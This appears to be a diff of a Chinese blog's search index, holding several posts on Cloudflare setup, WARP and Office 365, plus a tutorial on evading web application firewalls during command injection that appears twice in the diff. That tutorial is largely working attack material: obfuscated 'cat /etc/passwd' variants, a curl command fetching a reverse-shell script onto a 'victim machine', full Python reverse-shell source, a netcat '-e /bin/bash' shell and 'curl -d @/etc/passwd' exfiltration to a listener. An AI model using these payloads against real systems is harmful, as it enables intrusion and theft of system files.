+<p>Mochazz</p>
+<p>root@kali:~# echo Mo”’chazz’</p>
+<p>Mochazz</p>
+<p>root@kali:~# echo ‘Mo”chazz’</p>
+<p>Mochazz</p>
+<p>root@kali:~# echo ‘M’och’az’z</p>
+<p>Mochazz</p>
+<p>看一条pm匹配规则（防火墙规则）</p>
+<p># Detect suspicious client by looking at the user agent identification</p>
+<p>SecRule REQUEST_HEADERS:User-Agent “@pm passwd shadow” “id:166″</p>
+<p>这条规则将忽略大小写进行匹配，如果匹配中passwd或shadow词组，即进行阻断，但是如果我们使用字符串拼接，则可以绕过改规则</p>
+<p>root@kali:~# &#x2F;’b’i”n&#x2F;’c”a’t &#x2F;e’t’c&#x2F;p”as”sw’d’</p>
+<p><img src="https://cdn.alone-hk.cn/blog/images/post/img/uploads/2022/08/unnamed-file-24.png" alt="图片"></p>
+<p>使用以下命令在受害机上下载用于反弹shell的脚本</p>
+<p>curl -v “<a href="http://vps的ip/shell.py%E2%80%9D">http://VPS的IP/shell.py”</a> -o &#x2F;tmp&#x2F;shell.py</p>
+<p><img src="https://cdn.alone-hk.cn/blog/images/post/img/uploads/2022/08/unnamed-file-25.png" alt="图片"></p>
+<p>shell.py 代码如下</p>
+<p>#!&#x2F;usr&#x2F;bin&#x2F;python</p>
+<p>import socket,subprocess,os</p>
+<p>s&#x3D;socket.socket(socket.AF_INET,socket.SOCK_STREAM)</p>
+<p>s.connect((“<my ip address>”,2375))</p>
+<p>os.dup2(s.fileno(),0)</p>
+<p>os.dup2(s.fileno(),1)</p>
+<p>os.dup2(s.fileno(),2)</p>
+<p>p&#x3D;subprocess.call([“&#x2F;bin&#x2F;sh”,”-i”])</p>
+<p>提前在你的VPS上用nc侦听一个端口</p>
+<p>nc -lvp [port]</p>
+<p><img src="https://cdn.alone-hk.cn/blog/images/post/img/uploads/2022/08/unnamed-file-26.png" alt="图片"></p>
+<p>更进一步，我们可以将点分十进制的IP转换成长整数IP，例如</p>
+<p>curl -v “<a href="http://127.0.0.1/shell.py%E2%80%9D">http://127.0.0.1/shell.py”</a> -o &#x2F;tmp&#x2F;shell.py</p>
+<p>curl -v “<a href="http://127.0.0.1/shell.py%E2%80%9D">http://2130706433/shell.py”</a> -o &#x2F;tmp&#x2F;shell.py</p>
+<p>使用 \ 符号来绕过WAF</p>
+<p>root@kali:~# c\a\t &#x2F;etc&#x2F;passwd</p>
+<p>root:x:0:0:root:&#x2F;root:&#x2F;bin&#x2F;bash</p>
+<p>daemon:x:1:1:daemon:&#x2F;usr&#x2F;sbin:&#x2F;usr&#x2F;sbin&#x2F;nologin</p>
+<p>bin:x:2:2:bin:&#x2F;bin:&#x2F;usr&#x2F;sbin&#x2F;nologin</p>
+<p>sys:x:3:3:sys:&#x2F;dev:&#x2F;usr&#x2F;sbin&#x2F;nologin</p>
+<p>sync:x:4:65534:sync:&#x2F;bin:&#x2F;bin&#x2F;sync</p>
+<p>games:x:5:60:games:&#x2F;usr&#x2F;games:&#x2F;usr&#x2F;sbin&#x2F;nologin</p>
+<p>使用 \ 符号加回车来绕过WAF</p>
+<p>root@kali:~# c\</p>
+<p>&gt; at &#x2F;e’t’c&#x2F;p”a’s’swd</p>
+<p>root:x:0:0:root:&#x2F;root:&#x2F;bin&#x2F;bash</p>
+<p>daemon:x:1:1:daemon:&#x2F;usr&#x2F;sbin:&#x2F;usr&#x2F;sbin&#x2F;nologin</p>
+<p>bin:x:2:2:bin:&#x2F;bin:&#x2F;usr&#x2F;sbin&#x2F;nologin</p>
+<p>sys:x:3:3:sys:&#x2F;dev:&#x2F;usr&#x2F;sbin&#x2F;nologin</p>
+<p>sync:x:4:65534:sync:&#x2F;bin:&#x2F;bin&#x2F;sync</p>
+<p>使用curl -d参数读取本地文件</p>
+<p>curl -d @&#x2F;<file> <remote server></p>
+<p>例如</p>
+<p>curl -d @&#x2F;etc&#x2F;passwd 127.0.0.1:8888</p>
+<p># 在本地侦听8888端口即可接受到数据</p>
+<p><img src="https://cdn.alone-hk.cn/blog/images/post/img/uploads/2022/08/unnamed-file-27.png" alt="图片"></p>
+]]></content>
+      <categories>
+        <category>安全</category>
+      </categories>
+      <tags>
+        <tag>web</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>域名注册教学和cloudflare域名解析教程</title>
+    <url>/2023/07/21/%E5%9F%9F%E5%90%8D%E6%B3%A8%E5%86%8C%E6%95%99%E5%AD%A6%E5%92%8Ccloudflare%E5%9F%9F%E5%90%8D%E8%A7%A3%E6%9E%90%E6%95%99%E7%A8%8B/</url>
+    <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>域名注册教学和cloudflare域名解析教程</p>
+<span id="more"></span>
+
+<p>视频教程: <a href="https://short.alone-hk.cn/6sugZ">https://short.alone-hk.cn/6sugZ</a></p>
+<p>cloudflare入口: <a href="https://cloudflare.com/">https://cloudflare.com</a></p>
+<p>godaddy入口: <a href="https://www.godaddy.com/">https://www.godaddy.com/</a></p>
+<p>首先注册一个域名添加到cloudflare并修改NS记录为cloudflare</p>
+<p>NS记录在注册商</p>
+<p><img src="https://cdn.alone-hk.cn/blog/images/post/img/uploads/2023/01/image-1.png" alt="img">CF NS记录页面</p>
+<p>选用自定义DNS并改成cloudflare的记录</p>
+<p><img src="https://cdn.alone-hk.cn/blog/images/post/img/uploads/2023/01/image-3.png" alt="img">NS注册商修改</p>
+<p>接下来配置DNS解析</p>
+<p>添加需要代理的地址选择A记录 名字填写需要代理的地址如www 填写服务器源ip</p>
+<p>将Proxied打开变为黄色代表成功 点击完成</p>
+<p>SSL证书获取</p>
+<p>点击SSL&#x2F;TLS — Origin Server — Create Certificate 创建证书</p>
+<p>如无特殊需要默认即可 默认会创建一个15年的证书 创建完成后要记得保存key 只出现一次(重要)! ! !</p>
+<p>将prm与key部署到服务器即可</p>
+<p>退回到Overview 选择Full (strict)</p>
+<p>到此恭喜你成功了!</p>
+]]></content>
+      <categories>
+        <category>安全</category>
+      </categories>
+      <tags>
+        <tag>cloudflare</tag>
+        <tag>免费cdn</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>实战-深度解析逻辑漏洞原理</title>
     <url>/2023/07/22/%E5%AE%9E%E6%88%98-%E6%B7%B1%E5%BA%A6%E8%A7%A3%E6%9E%90%E9%80%BB%E8%BE%91%E6%BC%8F%E6%B4%9E%E5%8E%9F%E7%90%86/</url>
     <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>0x01 登陆处 0x02 密码找回 0x03 支付 0x04 越权</p>
@@ -1403,155 +1555,27 @@
       </tags>
   </entry>
   <entry>
-    <title>使用cloudflarre warp保护你的ip</title>
-    <url>/2023/08/09/%E4%BD%BF%E7%94%A8cloudflarre-warp%E4%BF%9D%E6%8A%A4%E4%BD%A0%E7%9A%84ip/</url>
-    <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>cloudfare出品的WARP，它支持多种平台，windows 、Linux、MacOS 和安卓</p>
+    <title>提高Cloudflare站点在中国的体验</title>
+    <url>/2023/07/21/%E6%8F%90%E9%AB%98Cloudflare%E7%AB%99%E7%82%B9%E5%9C%A8%E4%B8%AD%E5%9B%BD%E7%9A%84%E4%BD%93%E9%AA%8C/</url>
+    <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>中国对Cloudflare网络的速度会有很大程度的劣化，所以在上面的网站访问速度也会非常烂</p>
 <span id="more"></span>
 
-<p>最近比较火的一个魔法，那就是由cloudfare出品的WARP，它支持多种平台，windows 、Linux、MacOS 和安卓，苹果端都可以轻松使用。不仅如此，只要我们注册一个团队账户，还可以无限流量使用，而且速度丝毫不差，比起很多免费的魔法来说，真的是非常的流畅，在YouTube上看4k视频也是轻轻松松。</p>
-<p>相信不少小伙伴已经体验过了，但是还有一部分小伙伴非常疑惑，为什么自己安装测试之后，发现和博主说的相差很大，不仅网速非常卡，而且有一部分甚至无法连接，一直卡在链接界面。那是因为啊，通过这个WARP客户端自动分配的对端IP地址，仅仅是根据你所在地的位置，分配一个就近的ip ，而不是分配一个网速最快的，延迟最小的IP地址。也就是说，有一部分同学需要通过优选IP，才能实现更低延迟，更快的速度！<br>那么我们现在就来讲一下，如何通过优选IP来让WARP实现真正的高速低延迟的访问，解决大家无法连接，或者连接上也非常卡的问题。</p>
-<p>为了照顾很多新手同学，我就从注册和下载客户端开始讲起，已经知道如何操作使用的同学，可以直接跳到视频后半部分，观看如何进行IP优选。</p>
-<h2 id="正式开始"><a href="#正式开始" class="headerlink" title="正式开始"></a>正式开始</h2><p>1、访问网址：<a href="https://1.1.1.1/">https://1.1.1.1/</a> 这个网址打不开的同学，<strong>直接从第4步开始操作。</strong> <em><strong><del>那就没办法了吗？</del> 可使用博主提前下载好的安装包</strong></em>  <a href="https://drive.alone-hk.cn/zyxz/10.%E5%B0%8F%E5%B7%A5%E5%85%B7/warp/">点我下载</a>  <strong>若打开提示NOxxx在浏览器地址栏刷新一下就好</strong></p>
-<p>若下载太慢请使用 <a href="https://www.bilibili.com/video/BV11W4y1g7QV/?share_source=copy_web&vd_source=3f75256c56cdcaf5410b3d911906f5bb"><strong>IDM</strong></a>  下载</p>
-<p>2、根据自己的情况，下载对应的客户端，这里需要注意的是，使用iPhone的同学，请用<strong>美区Apple ID</strong>进行下载。</p>
-<p>3、我这里下载windows客户端，下载完成后，点击安装。</p>
-<p><a href="https://imgse.com/i/pPezR2j"><img src="https://s1.ax1x.com/2023/08/10/pPezR2j.png" alt="pPezR2j.png"></a></p>
-<p>4、打开cloudflare官方网站：<a href="https://www.cloudflare.com/zh-cn/">https://www.cloudflare.com/zh-cn/</a> 并进行注册</p>
-<p><a href="https://imgse.com/i/pPez2GQ"><img src="https://s1.ax1x.com/2023/08/10/pPez2GQ.png" alt="pPez2GQ.png"></a></p>
-<p>5、来到左侧列表里的Zero Trust<br>，根据提示一步步注册账号，选择0元的！到结账那一步，直接关闭网页，就等于跳过绑定支付方式。</p>
-<p><a href="https://imgse.com/i/pPezgPg"><img src="https://s1.ax1x.com/2023/08/10/pPezgPg.png" alt="pPezgPg.png"></a></p>
-<p>6、再次回到cloudflare官方网站，点击左侧列表的Zero Trust之后，点击左侧列表my team 第一个，添加邮箱后缀，<strong>如果是谷歌邮箱，那么后缀就是@gmail，如果是qq邮箱，那后缀就是@qq.com</strong></p>
-<p><a href="https://imgse.com/i/pPezWxs"><img src="https://s1.ax1x.com/2023/08/10/pPezWxs.png" alt="pPezWxs.png"></a></p>
-<p>7、添加完成后，也可以直接在此处下载客户端。回到WARP，点击偏好设置，找到账号，登录刚刚申请好的Zero Trust账户即可！</p>
-<p><a href="https://imgse.com/i/pPez4rq"><img src="https://s1.ax1x.com/2023/08/10/pPez4rq.png" alt="pPez4rq.png"></a></p>
-<p><a href="https://imgse.com/i/pPezbiF"><img src="https://s1.ax1x.com/2023/08/10/pPezbiF.png" alt="pPezbiF.png"></a></p>
-<p>6、另一种无限流量获取方式：TG搜索机器人@generatewarpplusbot进行流量添加，需要加入2个群组，回答一个数学题，回答完成后，会送一个密钥，密钥复制，来到WARP客户端，点击偏好设置，点击更改密钥，粘贴刚刚获取的密钥。</p>
-<p><a href="https://imgse.com/i/pPezhMn"><img src="https://s1.ax1x.com/2023/08/10/pPezhMn.png" alt="pPezhMn.png"></a></p>
-<p><a href="https://imgse.com/i/pPezTaT"><img src="https://s1.ax1x.com/2023/08/10/pPezTaT.png" alt="pPezTaT.png"></a></p>
-<p>若无法使用的话这里博主会在公众号不定期更新密钥 <a href="https://mp.weixin.qq.com/mp/profile_ext?action=home&__biz=MzkzNzUyMjQ3Ng==&scene=124#wechat_redirect">点我回复关键字 “warp key”获取</a></p>
-<p>7、想要优选IP的同学，下载这个优选IP程序：<a href="https://short.alone-hk.cn/9qK6B">点击下载</a></p>
-<p><a href="https://imgse.com/i/pPez5q0"><img src="https://s1.ax1x.com/2023/08/10/pPez5q0.png" alt="pPez5q0.png"></a></p>
-<p>8、使用优选IP软件进行优选，2种方式，首先关闭WARP的连接。点击自动方式，自动的如果出错，就换手动的。手动方式1，打开操作。完成后打开根目录的输出文件，选择第一个延迟较低的ip地址和端口。再次打开手动方式2，右键粘贴刚刚的ip地址和端口。回车确认。WARP会自动连接。这就等于优选成功了！</p>
-<p><a href="https://imgse.com/i/pPez7IU"><img src="https://s1.ax1x.com/2023/08/10/pPez7IU.png" alt="pPez7IU.png"></a></p>
+<p>从此，Cloudflare不再是减速CDN了</p>
+<h1 id="起因"><a href="#起因" class="headerlink" title="起因"></a>起因</h1><p>众所周知，因为很多人用Cloudflare当作梯子中转之类的原因，中国对Cloudflare网络的速度会有很大程度的劣化，所以在上面的网站访问速度也会非常烂。最近我发现了一个不错的办法可以在一定程度上避免这个问题，所以今天就来说一说。</p>
+<h1 id="普通用户的解决方法"><a href="#普通用户的解决方法" class="headerlink" title="普通用户的解决方法"></a>普通用户的解决方法</h1><p>对于网站的访问者来说，使用<a href="https://github.com/XIU2/CloudflareSpeedTest">CloudflareSpeedTest</a>这个工具就挺不错的，它能检测到当前网络连哪个IP是最好的。因为Cloudflare网络用的是Anycast，无论从哪个IP进入都可以，所以用这个检测出来的IP直接改Hosts访问就能解决访问网站慢的问题。<br>不过有些地区可能是服务商主动对Cloudflare的IP段进行限速，那这样有可能测试出来没有可以使用的节点，那么还有一种方法，网络上有些可能是企业之类的人会反代Cloudflare的网站用于解决在国内访问慢的问题，并且没有对host头做限制，那么这些第三方的节点同样也可以作为访问Cloudflare网站的方法。具体怎么找到这样的IP有一个<a href="https://github.com/ip-scanner/cloudflare">仓库</a>每天都会扫描全网去找像这样的节点。<br>当然这些节点也不是所有的IP从中国连接速度都很好，这时候可以把这个仓库的所有IP收集起来然后再丢给CloudflareSpeedTest去测试，具体我写了个简单的脚本来处理：</p>
+<pre><code>git clone https://github.com/ip-scanner/cloudflare.git
+cat cloudflare/*.txt &gt; proxy.txt
+./CloudflareST -allip -sl 0.1 -f proxy.txt -n 500
+</code></pre>
+<p>这样获得的第三方IP就基本上不会被限速，里面甚至有可能有通过IPLC或者IEPL的节点，包括拿来当梯子中转速度都几乎可以跑满带宽，另外还有一个优点是这样Cloudflare获得的IP就是第三方节点的IP，可以起到匿名的作用。</p>
+<h1 id="对于站长的解决方法"><a href="#对于站长的解决方法" class="headerlink" title="对于站长的解决方法"></a>对于站长的解决方法</h1><p>上面的方法相当于是用户自己去解决访问的问题，但是操作可能还是会有点复杂，所以对于网站站长来说不可能去期待访客通过这种方法来提高访问自己网站的速度。不过Cloudflare网站接入只能通过NS方式接入，这样接入的话域名解析的IP就是自动分配的，没办法自己设定解析，也就不能选择更合适的IP，另外之前用CF Partner通过CNAME接入的方法基本上都全死光了，那现在应该怎么办呢？后来我搜了一下，Cloudflare原来已经提供了官方通过CNAME接入的方法（应该是新加的功能），除了要绑信用卡之外就没别的要求了。<br>在使用这个功能之前，必须先有2个域名，一个是不重要的域名，通过NS方式接入Cloudflare，另一个是主要使用的域名，可以接到Cloudflare上，也可以接到别的NS服务商上。然后在那个不重要的域名中先设定好源站的解析，可以解析到“@”或者随便一个二级域名也可以，并且打开代理。然后点开SSL&#x2F;TLS-&gt;自定义主机名，第一次使用需要绑定信用卡或者PayPal，好像是因为它是个什么预付费的项目，免费100个CNAME，超过100个每个0.1USD。打开以后在回退源中输入刚刚设置好解析的那个域名，当回退源状态显示有效后就可以添加自定义主机名了。这里添加的主机名就是主要使用的域名，输入后根据提示在主域名上设定好TXT记录，完成后只要看到刚刚设定的主机名后面跟了两个有效就可以了。<br>这样准备工作就做完了，现在只要把主域名的解析设定到Cloudflare网络的任意节点，它就会自动连接到不重要的域名所解析的IP上。至于怎么获得优秀的IP，就可以像普通用户那样操作了，获得优秀的IP以后我们就可以设定一个A记录解析过去。<br>不过这里需要注意一些地方，如果使用的优选IP是Cloudflare官方的IP，那基本上也不会有什么问题，只是这个IP可能有些地区还是会访问缓慢，毕竟它也算是在重点关注对象中。如果是选择第三方节点IP，大多数情况速度都能保障，但是有个很大的问题就是那些节点的主人如果发现了你在使用他们的节点，他们是可以很轻易的进行中间人攻击的，毕竟域名都解析过去了，整个SSL证书也很简单，为了能避免这个问题一定要开启“证书透明度监视”保证能在第一时间避免有人进行中间人攻击。另外还有一个问题就是既然第三方IP可以匿名，那么网站也没办法获取到用户的真实IP地址了，像Cloudflare一些根据IP的防火墙也会无法生效，像WAF中的速率限制规则是万万不能开的，开了很大可能网站就访问不了了。还有就是DDoS是可以击垮第三方节点的，可能会使网站的可用性下降。所以如果对速度没有特别在意的情况下还是解析到官方IP上更好一些。<br>所以为了避免节点可能会用不了的情况，我有个想法（因为我没有大陆地区的服务器所以只是设想），之前我用过一个可以给Cloudflare设定DDNS的脚本，叫<a href="https://github.com/aipeach/cloudflare-api-v4-ddns">cloudflare-api-v4-ddns</a>，原本它是去请求获取本机IP的API设定解析的，那么如果把上面优选IP的结果输入到这个脚本中，放到国内的服务器上，每天自动执行一次，那这样我的网站不就会一直使用最优秀的IP了嘛，可惜我没有国内的服务器，改起来还要费点事就算了吧。</p>
+<h1 id="感想"><a href="#感想" class="headerlink" title="感想"></a>感想</h1><p>有了很多辅助的工具，能让Cloudflare不再成为减速CDN，那它岂不是可以吊打国内其他CDN厂商了?，果然还是良心厂商啊。</p>
 ]]></content>
       <categories>
         <category>安全</category>
       </categories>
       <tags>
         <tag>cloudflare</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>域名注册教学和cloudflare域名解析教程</title>
-    <url>/2023/07/21/%E5%9F%9F%E5%90%8D%E6%B3%A8%E5%86%8C%E6%95%99%E5%AD%A6%E5%92%8Ccloudflare%E5%9F%9F%E5%90%8D%E8%A7%A3%E6%9E%90%E6%95%99%E7%A8%8B/</url>
-    <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>域名注册教学和cloudflare域名解析教程</p>
-<span id="more"></span>
-
-<p>视频教程: <a href="https://short.alone-hk.cn/6sugZ">https://short.alone-hk.cn/6sugZ</a></p>
-<p>cloudflare入口: <a href="https://cloudflare.com/">https://cloudflare.com</a></p>
-<p>godaddy入口: <a href="https://www.godaddy.com/">https://www.godaddy.com/</a></p>
-<p>首先注册一个域名添加到cloudflare并修改NS记录为cloudflare</p>
-<p>NS记录在注册商</p>
-<p><img src="https://cdn.alone-hk.cn/blog/images/post/img/uploads/2023/01/image-1.png" alt="img">CF NS记录页面</p>
-<p>选用自定义DNS并改成cloudflare的记录</p>
-<p><img src="https://cdn.alone-hk.cn/blog/images/post/img/uploads/2023/01/image-3.png" alt="img">NS注册商修改</p>
-<p>接下来配置DNS解析</p>
-<p>添加需要代理的地址选择A记录 名字填写需要代理的地址如www 填写服务器源ip</p>
-<p>将Proxied打开变为黄色代表成功 点击完成</p>
-<p>SSL证书获取</p>
-<p>点击SSL&#x2F;TLS — Origin Server — Create Certificate 创建证书</p>
-<p>如无特殊需要默认即可 默认会创建一个15年的证书 创建完成后要记得保存key 只出现一次(重要)! ! !</p>
-<p>将prm与key部署到服务器即可</p>
-<p>退回到Overview 选择Full (strict)</p>
-<p>到此恭喜你成功了!</p>
-]]></content>
-      <categories>
-        <category>安全</category>
-      </categories>
-      <tags>
-        <tag>cloudflare</tag>
-        <tag>免费cdn</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>命令注入之Web应用防火墙绕过技巧</title>
-    <url>/2023/07/22/%E5%91%BD%E4%BB%A4%E6%B3%A8%E5%85%A5%E4%B9%8BWeb%E5%BA%94%E7%94%A8%E9%98%B2%E7%81%AB%E5%A2%99%E7%BB%95%E8%BF%87%E6%8A%80%E5%B7%A7/</url>
-    <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>使用通配符绕过防火墙规则 例如使用 &#x2F;???&#x2F;c?t &#x2F;?t?&#x2F;p??swd 来代替 cat &#x2F;etc&#x2F;passwd &#x2F;???&#x2F;c?t &#x2F;?t?&#x2F;p??swd 其实匹配到的是 &#x2F;bash&#x2F;cat &#x2F;etc&#x2F;passwd</p>
-<span id="more"></span>
-
-<p>使用通配符绕过防火墙规则</p>
-<p>例如使用 &#x2F;???&#x2F;c?t &#x2F;?t?&#x2F;p??swd 来代替 cat &#x2F;etc&#x2F;passwd</p>
-<p>&#x2F;???&#x2F;c?t &#x2F;?t?&#x2F;p??swd 其实匹配到的是 &#x2F;bash&#x2F;cat &#x2F;etc&#x2F;passwd</p>
-<p><img src="https://cdn.alone-hk.cn/blog/images/post/img/uploads/2022/08/unnamed-file-22.png" alt="图片"></p>
-<p>有时候我们想用netcat在目标机器上反弹一个端口，那么可以如下操作：</p>
-<p>&#x2F;???&#x2F;n? -e &#x2F;???&#x2F;b??h 127.0.0.1 6666</p>
-<p># &#x2F;bin&#x2F;nc -e &#x2F;bin&#x2F;bash 127.0.0.1 6666</p>
-<p># -e 后面跟上你要执行的程序，在连接成功后会自动运行该程序</p>
-<p><img src="https://cdn.alone-hk.cn/blog/images/post/img/uploads/2022/08/unnamed-file-23.png" alt="图片"></p>
-<p>当然，你还可以使用*星号、[0-9]字符集等匹配符来获取相关信息，有关标准通配符的更多信息可以在终端中键入 命令 man 7 glob，按照手册进行学习。</p>
-<p>使用字符串拼接绕过防火墙规则</p>
-<p>连接字符串的操作符主要有以下几种</p>
-<p>在python、Java中使用 + 号；在PHP、perl中使用 . 号；在lua语言中则使用 .. 符号来连接字符串。而这些编程语言中的一些字符串连接符，有时候在bash中也可以达到字符连接的效果，这就导致我们可以绕过一些Web应用防火墙规则(例如基于关键词匹配的防火墙规则)。</p>
-<p>root@kali:~# echo Mochazz</p>
-<p>Mochazz</p>
-<p>root@kali:~# echo Mo”’chazz’</p>
-<p>Mochazz</p>
-<p>root@kali:~# echo ‘Mo”chazz’</p>
-<p>Mochazz</p>
-<p>root@kali:~# echo ‘M’och’az’z</p>
-<p>Mochazz</p>
-<p>看一条pm匹配规则（防火墙规则）</p>
-<p># Detect suspicious client by looking at the user agent identification</p>
-<p>SecRule REQUEST_HEADERS:User-Agent “@pm passwd shadow” “id:166″</p>
-<p>这条规则将忽略大小写进行匹配，如果匹配中passwd或shadow词组，即进行阻断，但是如果我们使用字符串拼接，则可以绕过改规则</p>
-<p>root@kali:~# &#x2F;’b’i”n&#x2F;’c”a’t &#x2F;e’t’c&#x2F;p”as”sw’d’</p>
-<p><img src="https://cdn.alone-hk.cn/blog/images/post/img/uploads/2022/08/unnamed-file-24.png" alt="图片"></p>
-<p>使用以下命令在受害机上下载用于反弹shell的脚本</p>
-<p>curl -v “<a href="http://vps的ip/shell.py%E2%80%9D">http://VPS的IP/shell.py”</a> -o &#x2F;tmp&#x2F;shell.py</p>
-<p><img src="https://cdn.alone-hk.cn/blog/images/post/img/uploads/2022/08/unnamed-file-25.png" alt="图片"></p>
-<p>shell.py 代码如下</p>
-<p>#!&#x2F;usr&#x2F;bin&#x2F;python</p>
-<p>import socket,subprocess,os</p>
-<p>s&#x3D;socket.socket(socket.AF_INET,socket.SOCK_STREAM)</p>
-<p>s.connect((“<my ip address>”,2375))</p>
-<p>os.dup2(s.fileno(),0)</p>
-<p>os.dup2(s.fileno(),1)</p>
-<p>os.dup2(s.fileno(),2)</p>
-<p>p&#x3D;subprocess.call([“&#x2F;bin&#x2F;sh”,”-i”])</p>
-<p>提前在你的VPS上用nc侦听一个端口</p>
-<p>nc -lvp [port]</p>
-<p><img src="https://cdn.alone-hk.cn/blog/images/post/img/uploads/2022/08/unnamed-file-26.png" alt="图片"></p>
-<p>更进一步，我们可以将点分十进制的IP转换成长整数IP，例如</p>
-<p>curl -v “<a href="http://127.0.0.1/shell.py%E2%80%9D">http://127.0.0.1/shell.py”</a> -o &#x2F;tmp&#x2F;shell.py</p>
-<p>curl -v “<a href="http://127.0.0.1/shell.py%E2%80%9D">http://2130706433/shell.py”</a> -o &#x2F;tmp&#x2F;shell.py</p>
-<p>使用 \ 符号来绕过WAF</p>
-<p>root@kali:~# c\a\t &#x2F;etc&#x2F;passwd</p>
-<p>root:x:0:0:root:&#x2F;root:&#x2F;bin&#x2F;bash</p>
-<p>daemon:x:1:1:daemon:&#x2F;usr&#x2F;sbin:&#x2F;usr&#x2F;sbin&#x2F;nologin</p>
-<p>bin:x:2:2:bin:&#x2F;bin:&#x2F;usr&#x2F;sbin&#x2F;nologin</p>
-<p>sys:x:3:3:sys:&#x2F;dev:&#x2F;usr&#x2F;sbin&#x2F;nologin</p>
-<p>sync:x:4:65534:sync:&#x2F;bin:&#x2F;bin&#x2F;sync</p>
-<p>games:x:5:60:games:&#x2F;usr&#x2F;games:&#x2F;usr&#x2F;sbin&#x2F;nologin</p>
-<p>使用 \ 符号加回车来绕过WAF</p>
-<p>root@kali:~# c\</p>
-<p>&gt; at &#x2F;e’t’c&#x2F;p”a’s’swd</p>
-<p>root:x:0:0:root:&#x2F;root:&#x2F;bin&#x2F;bash</p>
-<p>daemon:x:1:1:daemon:&#x2F;usr&#x2F;sbin:&#x2F;usr&#x2F;sbin&#x2F;nologin</p>
-<p>bin:x:2:2:bin:&#x2F;bin:&#x2F;usr&#x2F;sbin&#x2F;nologin</p>
-<p>sys:x:3:3:sys:&#x2F;dev:&#x2F;usr&#x2F;sbin&#x2F;nologin</p>
-<p>sync:x:4:65534:sync:&#x2F;bin:&#x2F;bin&#x2F;sync</p>
-<p>使用curl -d参数读取本地文件</p>
-<p>curl -d @&#x2F;<file> <remote server></p>
-<p>例如</p>
-<p>curl -d @&#x2F;etc&#x2F;passwd 127.0.0.1:8888</p>
-<p># 在本地侦听8888端口即可接受到数据</p>
-<p><img src="https://cdn.alone-hk.cn/blog/images/post/img/uploads/2022/08/unnamed-file-27.png" alt="图片"></p>
-]]></content>
-      <categories>
-        <category>安全</category>
-      </categories>
-      <tags>
-        <tag>web</tag>
       </tags>
   </entry>
   <entry>
@@ -1581,55 +1605,6 @@
 <h3 id="windows"><a href="#windows" class="headerlink" title="windows"></a>windows</h3><p>暂无</p>
 <h3 id="Linux"><a href="#Linux" class="headerlink" title="Linux"></a>Linux</h3><p>暂无</p>
 ]]></content>
-  </entry>
-  <entry>
-    <title>最简单的白嫖office 365 E5 账号</title>
-    <url>/2023/07/21/%E6%9C%80%E7%AE%80%E5%8D%95%E7%9A%84%E7%99%BD%E5%AB%96office-365-E5-%E8%B4%A6%E5%8F%B7/</url>
-    <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>office 365 E5 账号教程</p>
-<span id="more"></span>
-
-<p>注册入口</p>
-<p><a href="https://developer.microsoft.com/zh-cn/microsoft-365/dev-program">https://developer.microsoft.com/zh-cn/microsoft-365/dev-program</a></p>
-<p>1T改成5T</p>
-<p><a href="https://admin.onedrive.com/?v=StorageSettings">https://admin.onedrive.com/?v=StorageSettings</a></p>
-<p>添加新用户</p>
-<p><a href="https://admin.microsoft.com/">https://admin.microsoft.com</a></p>
-<p>续签API设置</p>
-<p><a href="https://portal.azure.com/#blade/Microsoft_AAD_IAM/ActiveDirectoryMenuBlade/RegisteredApps">https://portal.azure.com/#blade/Microsoft_AAD_IAM/ActiveDirectoryMenuBlade/RegisteredApps</a></p>
-<p>E5续签软件下载</p>
-<p><a href="https://e5renew.com/">https://e5renew.com/</a></p>
-<p>如果你有VPS可以尝试自建续订服务</p>
-]]></content>
-      <categories>
-        <category>实用分享</category>
-      </categories>
-      <tags>
-        <tag>Onedrive</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>提高Cloudflare站点在中国的体验</title>
-    <url>/2023/07/21/%E6%8F%90%E9%AB%98Cloudflare%E7%AB%99%E7%82%B9%E5%9C%A8%E4%B8%AD%E5%9B%BD%E7%9A%84%E4%BD%93%E9%AA%8C/</url>
-    <content><![CDATA[<link rel="stylesheet" class="aplayer-secondary-style-marker" href="\assets\css\APlayer.min.css"><script src="\assets\js\APlayer.min.js" class="aplayer-secondary-script-marker"></script><p>中国对Cloudflare网络的速度会有很大程度的劣化，所以在上面的网站访问速度也会非常烂</p>
-<span id="more"></span>
-
-<p>从此，Cloudflare不再是减速CDN了</p>
-<h1 id="起因"><a href="#起因" class="headerlink" title="起因"></a>起因</h1><p>众所周知，因为很多人用Cloudflare当作梯子中转之类的原因，中国对Cloudflare网络的速度会有很大程度的劣化，所以在上面的网站访问速度也会非常烂。最近我发现了一个不错的办法可以在一定程度上避免这个问题，所以今天就来说一说。</p>
